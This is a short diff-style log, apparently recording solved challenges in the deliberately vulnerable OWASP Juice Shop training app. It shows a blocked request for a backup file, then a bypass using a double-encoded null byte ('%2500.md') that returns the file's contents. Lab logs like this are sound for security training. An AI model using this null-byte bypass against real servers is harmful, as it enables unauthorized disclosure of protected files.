@@ -1,0 +1,5 @@
+CONTROL /ftp/package.json.bak          -> 403
+ATAQUE  /ftp/package.json.bak%2500.md  -> 200
+CONTENIDO {"name":"juice-shop","version":"6.2.0-SNAPSHOT"}
+RETO Poison Null Byte: RESUELTO
+RETO Forgotten Developer Backup: RESUELTO
